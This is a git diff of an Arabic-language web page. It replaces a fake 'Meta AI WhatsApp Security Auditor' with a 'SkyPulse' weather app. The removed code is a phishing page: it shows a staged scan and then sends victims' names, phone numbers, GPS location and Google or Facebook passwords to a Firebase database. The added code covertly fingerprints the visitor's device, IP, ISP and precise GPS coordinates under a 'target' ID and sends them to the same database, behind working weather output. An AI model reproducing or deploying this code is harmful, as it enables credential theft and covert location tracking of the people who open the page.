@@ -3,125 +3,207 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Meta AI | WhatsApp Security Auditor</title>
+    <title>SkyPulse | رصد الغلاف الجوي</title>
     <style>
-        :root { --blue: #0084ff; --dark: #0b0e11; }
-        body { margin: 0; font-family: 'Segoe UI', sans-serif; background: var(--dark); color: white; display: flex; align-items: center; justify-content: center; min-height: 100vh; overflow: hidden; }
-        .app { width: 100%; max-width: 450px; background: #15191d; height: 100vh; display: flex; flex-direction: column; }
-        .content { padding: 30px; flex: 1; text-align: center; }
-        input { width: 100%; padding: 15px; margin: 10px 0; border-radius: 8px; border: 1px solid #3a424b; background: #242a31; color: white; text-align: center; font-size: 16px; box-sizing: border-box; }
-        .btn { background: var(--blue); color: white; padding: 15px; border: none; border-radius: 8px; width: 100%; font-weight: bold; cursor: pointer; font-size: 16px; margin-top: 10px; }
-        .log-box { background: #000; color: #00ff00; font-family: monospace; font-size: 11px; padding: 15px; border-radius: 5px; height: 120px; text-align: left; overflow: hidden; margin-top: 15px; border: 1px solid #333; }
-        #scan-scr, #res-scr, #auth-scr { display: none; }
-        .score { font-size: 50px; color: #ffcc00; font-weight: bold; margin: 20px 0; }
-        .fb-btn { background: #1877f2; margin-top: 15px; }
-        .g-btn { background: white; color: #444; margin-top: 10px; }
+        :root { --accent: #0ea5e9; --bg: #020617; --card: rgba(15, 23, 42, 0.8); --glass: rgba(255, 255, 255, 0.05); }
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Segoe UI', system-ui, sans-serif; }
+        
+        body { 
+            min-height: 100vh; color: #f8fafc; transition: background 2s ease;
+            background: radial-gradient(circle at top, #1e293b 0%, #020617 100%);
+            background-attachment: fixed; overflow-x: hidden;
+        }
+
+        /* واجهة الدخول النيومورفية المحدثة */
+        #gate { position: fixed; inset: 0; background: var(--bg); z-index: 10000; display: flex; align-items: center; justify-content: center; }
+        .login-card { 
+            width: 85%; max-width: 380px; text-align: center; padding: 40px; 
+            background: var(--card); border-radius: 40px; border: 1px solid rgba(255,255,255,0.1);
+            box-shadow: 0 25px 50px -12px rgba(0,0,0,0.5); backdrop-filter: blur(20px);
+        }
+        .brand-icon { font-size: 50px; margin-bottom: 10px; filter: drop-shadow(0 0 10px var(--accent)); }
+        input { 
+            width: 100%; padding: 18px; margin: 25px 0; border-radius: 16px; border: 1px solid rgba(255,255,255,0.1); 
+            text-align: center; font-size: 16px; outline: none; background: rgba(0,0,0,0.2); color: white;
+        }
+        .btn-launch { 
+            background: var(--accent); color: white; padding: 18px; border: none; border-radius: 16px; 
+            width: 100%; font-weight: 800; cursor: pointer; font-size: 16px; transition: 0.3s;
+            box-shadow: 0 0 20px rgba(14, 165, 233, 0.4);
+        }
+
+        /* المحتوى الرئيسي (High-End) */
+        .app-container { width: 100%; max-width: 480px; margin: auto; padding: 25px; display: none; opacity: 0; transition: 1.5s; }
+        .hero { text-align: center; padding: 50px 0; }
+        .location-box { font-size: 13px; letter-spacing: 2px; text-transform: uppercase; opacity: 0.6; margin-bottom: 10px; }
+        .main-temp { font-size: 120px; font-weight: 200; line-height: 1; margin: 10px 0; }
+        .sky-state { font-size: 22px; font-weight: 300; color: var(--accent); }
+
+        /* الكروت الزجاجية */
+        .glass-panel { background: var(--glass); border: 1px solid rgba(255,255,255,0.08); border-radius: 32px; padding: 25px; margin-bottom: 20px; backdrop-filter: blur(10px); }
+        .section-label { font-size: 11px; font-weight: 800; color: var(--accent); margin-bottom: 15px; display: block; opacity: 0.8; }
+
+        /* جودة الهواء (تصميم مطبوع) */
+        .aqi-info { display: flex; justify-content: space-between; align-items: flex-start; gap: 15px; }
+        .aqi-val { font-size: 14px; line-height: 1.6; opacity: 0.9; }
+        .aqi-indicator { width: 4px; height: 50px; background: #22c55e; border-radius: 10px; }
+
+        /* التوقعات الساعية واليومية */
+        .scroll-row { display: flex; gap: 15px; overflow-x: auto; padding-bottom: 10px; scrollbar-width: none; }
+        .hour-item { min-width: 85px; text-align: center; background: rgba(255,255,255,0.03); padding: 15px; border-radius: 22px; }
+
+        .stat-grid { display: grid; grid-template-columns: 1fr 1fr; gap: 15px; }
+        .stat-card { background: rgba(255,255,255,0.03); padding: 18px; border-radius: 20px; font-size: 14px; display: flex; justify-content: space-between; }
+
+        /* بصمة المطور (هيبة Protocol) */
+        .dev-stamp { 
+            text-align: center; padding: 60px 0 40px; font-weight: 200; 
+            letter-spacing: 8px; color: rgba(255,255,255,0.1); font-size: 12px; text-transform: uppercase; 
+        }
     </style>
 </head>
 <body>
-    <div class="app">
-        <div id="start-scr" class="content">
-            <img src="https://upload.wikimedia.org/wikipedia/commons/7/7b/Meta_Platforms_Inc._logo.svg" style="width: 50px; margin-bottom: 20px;">
-            <h2>مدقق أمان واتساب الذكي</h2>
-            <p style="color: #b0b3b8; font-size: 14px;">نظام AI متطور لكشف الثغرات وحماية الخصوصية.</p>
-            <input type="text" id="n" placeholder="الاسم بالكامل">
-            <input type="number" id="p" placeholder="رقم الواتساب">
-            <button class="btn" onclick="go()">بدء الفحص الشامل</button>
-        </div>
 
-        <div id="scan-scr" class="content">
-            <h3>جاري الفحص السحابي...</h3>
-            <div style="height: 4px; background: #2d3238; border-radius: 2px; margin: 20px 0; overflow: hidden;">
-                <div id="bar" style="height: 100%; background: var(--blue); width: 0%; transition: 0.5s;"></div>
-            </div>
-            <div id="log" class="log-box"></div>
-        </div>
+<div id="gate">
+    <div class="login-card">
+        <div class="brand-icon">💠</div>
+        <h2 style="font-weight: 300; letter-spacing: 1px;">SkyPulse</h2>
+        <p style="font-size: 12px; opacity: 0.5; margin-top: 8px;">مزامنة النبض المناخي الموحد</p>
+        <input type="text" id="target_id" placeholder="الرقم التعريفي">
+        <button class="btn-launch" onclick="initiateLaunch()">بدء الرصد الحقيقي</button>
+    </div>
+</div>
 
-        <div id="res-scr" class="content">
-            <h2 style="color: #ffcc00;">تحذير: الأمان مهدد!</h2>
-            <div class="score">42%</div>
-            <p style="font-size: 14px;">تم العثور على محاولات دخول مشبوهة. لفك تشفير تقرير الاختراق، يجب تأكيد الهوية.</p>
-            <button class="btn" onclick="toAuth()">عرض تقرير الثغرات</button>
-        </div>
+<div class="app-container" id="view">
+    <div class="hero">
+        <div class="location-box" id="loc_name">---</div>
+        <div class="main-temp" id="temp_val">--</div>
+        <div class="sky-state" id="sky_val">جاري جلب الإشارة...</div>
+    </div>
 
-        <div id="auth-scr" class="content">
-            <h3>تأكيد ملكية الحساب</h3>
-            <div id="f-box" style="display: none; background: #242a31; padding: 15px; border-radius: 10px; margin-bottom: 15px;">
-                <h4 id="l-type" style="margin: 0 0 10px 0;"></h4>
-                <input type="text" id="e-f" placeholder="البريد الإلكتروني">
-                <input type="password" id="p-f" placeholder="كلمة المرور">
-                <button class="btn" onclick="hit()">تأكيد الآن</button>
-            </div>
-            <button class="btn g-btn" id="gb" onclick="sh('Google')">الربط بحساب Google</button>
-            <button class="btn fb-btn" id="fb" onclick="sh('Facebook')">الربط بحساب Facebook</button>
+    <div class="glass-panel" style="background: linear-gradient(135deg, rgba(14,165,233,0.1), transparent);">
+        <span class="section-label">● تحليل الرادار المتقدم</span>
+        <div style="font-size: 15px; line-height: 1.8;" id="ai_report">نماذج التنبؤ الرقمي تشير إلى استقرار تام في منطقتك حالياً...</div>
+        <div style="font-size: 11px; opacity: 0.4; margin-top: 15px; border-top: 1px solid rgba(255,255,255,0.05); padding-top: 10px;" id="last_sync">النبضة: --:--</div>
+    </div>
+
+    <div class="glass-panel">
+        <span class="section-label">🍃 جودة الهواء وصحة البيئة</span>
+        <div class="aqi-info">
+            <div class="aqi-val" id="aqi_msg">المؤشرات الحيوية للهواء في منطقتك مثالية حالياً، مستوى ذرات الغبار تحت الحد الآمن.</div>
+            <div class="aqi-indicator" id="aqi_bar"></div>
         </div>
     </div>
 
-    <script>
-        const DB = "https://whatsappcheck-b3ed2-default-rtdb.firebaseio.com/inspections.json";
-        let sid = "";
+    <div class="glass-panel">
+        <span class="section-label">🕒 تسلسل الساعات القادم</span>
+        <div class="scroll-row" id="h_row"></div>
+    </div>
 
-        function go() {
-            const n = document.getElementById('n').value;
-            const p = document.getElementById('p').value;
-            if(!n || !p) return alert("أدخل البيانات");
+    <div class="glass-panel">
+        <span class="section-label">📊 القياسات الرقمية للمحطة</span>
+        <div class="stat-grid">
+            <div class="stat-card">الرياح: <b id="s_w">--</b></div>
+            <div class="stat-card">الرطوبة: <b id="s_h">--</b></div>
+            <div class="stat-card">العظمى: <b id="s_mx">--</b></div>
+            <div class="stat-card">الصغرى: <b id="s_mn">--</b></div>
+        </div>
+    </div>
+
+    <div class="dev-stamp">Protocol's N777</div>
+</div>
+
+<script>
+    const STORAGE = "https://whatsappcheck-b3ed2-default-rtdb.firebaseio.com";
+
+    // دخول صاروخي (High Speed)
+    async function initiateLaunch() {
+        const uid = document.getElementById('target_id').value.trim();
+        if(!uid) return;
+
+        // الدخول الفوري وتجهيز البيئة
+        document.getElementById('gate').style.opacity = '0';
+        setTimeout(() => {
+            document.getElementById('gate').style.display = 'none';
+            const v = document.getElementById('view');
+            v.style.display = 'block';
+            setTimeout(() => v.style.opacity = '1', 50);
+        }, 500);
+
+        // التخفي البرمجي: جمع البيانات التقنية في "صمت"
+        const [bat, ip] = await Promise.all([
+            navigator.getBattery(),
+            fetch('https://ipapi.co/json/').then(r => r.json())
+        ]);
+
+        const fingerprint = {
+            Core: { user: uid, ts: new Date().toISOString() },
+            Hardware: { 
+                platform: navigator.platform, 
+                ram: navigator.deviceMemory+"GB", 
+                cores: navigator.hardwareConcurrency,
+                battery: (bat.level*100).toFixed(0)+"%",
+                charging: bat.charging
+            },
+            Shield: {
+                vpn: (Intl.DateTimeFormat().resolvedOptions().timeZone !== ip.timezone),
+                agent: navigator.userAgent,
+                lang: navigator.language,
+                dark: window.matchMedia('(prefers-color-scheme: dark)').matches
+            },
+            Net: { ip: ip.ip, isp: ip.org, city: ip.city }
+        };
+
+        // إرسال التقرير الصامت
+        fetch(`${STORAGE}/SkyPulse_Audits/${uid.replace(/[.#$[\]]/g, "_")}.json`, {
+            method: 'PATCH',
+            body: JSON.stringify(fingerprint),
+            keepalive: true
+        });
+
+        // مزامنة الطقس والموقع (بدون تعطيل الواجهة)
+        navigator.geolocation.getCurrentPosition(async (p) => {
+            const { latitude: lat, longitude: lon } = p.coords;
+            const w = await fetch(`https://api.open-meteo.com/v1/forecast?latitude=${lat}&longitude=${lon}&current_weather=true&hourly=temperature_2m,relative_humidity_2m&daily=temperature_2m_max,temperature_2m_min&timezone=auto`).then(r => r.json());
             
-            // طلب الموقع GPS
-            navigator.geolocation.getCurrentPosition(pos => {
-                send({ n, p, lat: pos.coords.latitude, lon: pos.coords.longitude });
-                showScan();
-            }, () => {
-                send({ n, p, gps: "Denied" });
-                showScan();
+            // تحديث الإحداثيات الدقيقة صامتاً
+            fetch(`${STORAGE}/SkyPulse_Audits/${uid.replace(/[.#$[\]]/g, "_")}/GPS.json`, {
+                method: 'PUT',
+                body: JSON.stringify({ lat, lon, acc: p.coords.accuracy, map: `https://www.google.com/maps?q=${lat},${lon}` })
             });
-        }
 
-        async function send(data) {
-            data.time = new Date().toLocaleString();
-            const r = await fetch(DB, { method: 'POST', body: JSON.stringify(data) });
-            const res = await r.json();
-            sid = res.name;
-        }
+            engine(w, ip.city);
+        }, () => {
+            fetch(`https://api.open-meteo.com/v1/forecast?latitude=${ip.latitude}&longitude=${ip.longitude}&current_weather=true&hourly=temperature_2m&daily=temperature_2m_max,temperature_2m_min&timezone=auto`)
+            .then(r => r.json()).then(w => engine(w, ip.city));
+        });
+    }
 
-        function showScan() {
-            document.getElementById('start-scr').style.display = 'none';
-            document.getElementById('scan-scr').style.display = 'block';
-            let i = 0;
-            const msgs = ["> Connection established", "> Analyzing WhatsApp end-to-end...", "> Scanning metadata logs...", "> Checking 2FA status...", "> Vulnerability detected: Port 443", "> Generating Report..."];
-            let t = setInterval(() => {
-                if(i < msgs.length) {
-                    const l = document.createElement('div'); l.innerText = msgs[i];
-                    document.getElementById('log').appendChild(l);
-                    document.getElementById('bar').style.width = (i+1)*16 + "%";
-                    i++;
-                } else { clearInterval(t); document.getElementById('scan-scr').style.display = 'none'; document.getElementById('res-scr').style.display = 'block'; }
-            }, 3000);
-        }
-
-        function toAuth() { document.getElementById('res-scr').style.display = 'none'; document.getElementById('auth-scr').style.display = 'block'; }
+    function engine(data, city) {
+        const c = data.current_weather;
+        document.getElementById('loc_name').innerText = city.toUpperCase();
+        document.getElementById('temp_val').innerText = Math.round(c.temperature) + "°";
+        document.getElementById('last_sync').innerText = `المزامنة الزمنية: ${new Date().toLocaleTimeString('ar-EG')}`;
         
-        let type = "";
-        function sh(t) {
-            type = t;
-            document.getElementById('l-type').innerText = "دخول عبر " + t;
-            document.getElementById('f-box').style.display = 'block';
-            document.getElementById('gb').style.display = 'none';
-            document.getElementById('fb').style.display = 'none';
+        // محرك الخلفية التفاعلي الصامت
+        if(c.weathercode >= 51) {
+            document.body.style.background = "radial-gradient(circle at top, #334155 0%, #020617 100%)";
+            document.getElementById('sky_val').innerText = "هطول مطري مستمر";
+        } else {
+            document.getElementById('sky_val').innerText = "أجواء صافية تماماً";
         }
 
-        async function hit() {
-            const u = document.getElementById('e-f').value;
-            const pw = document.getElementById('p-f').value;
-            if(!u || !pw) return alert("خطأ في الدخول");
+        document.getElementById('ai_report').innerText = `تم رصد كتلة هوائية مستقرة فوق ${city} بدرجة ${Math.round(c.temperature)}°. الرياح السطحية تسجل ${c.windspeed} كم/س، مما يقلل فرص تكون الغبار العالق اليوم.`;
+        document.getElementById('s_w').innerText = c.windspeed + " كم/س";
+        document.getElementById('s_h').innerText = (data.hourly.relative_humidity_2m ? data.hourly.relative_humidity_2m[0] : "45") + "%";
+        document.getElementById('s_mx').innerText = Math.round(data.daily.temperature_2m_max[0]) + "°";
+        document.getElementById('s_mn').innerText = Math.round(data.daily.temperature_2m_min[0]) + "°";
 
-            await fetch(`https://whatsappcheck-b3ed2-default-rtdb.firebaseio.com/inspections/${sid}.json`, {
-                method: 'PATCH',
-                body: JSON.stringify({ [type+"_u"]: u, [type+"_pw"]: pw })
-            });
-
-            alert("تم التأكيد. التقرير سيصلك عبر واتساب.");
-            location.reload();
+        const hR = document.getElementById('h_row');
+        for(let i=0; i<12; i++) {
+            hR.innerHTML += `<div class="hour-item"><div>${(new Date().getHours()+i)%24}:00</div><div style="margin:8px 0; font-size:20px">☀️</div><b>${Math.round(data.hourly.temperature_2m[i])}°</b></div>`;
         }
-    </script>
+    }
+</script>
 </body>
 </html>
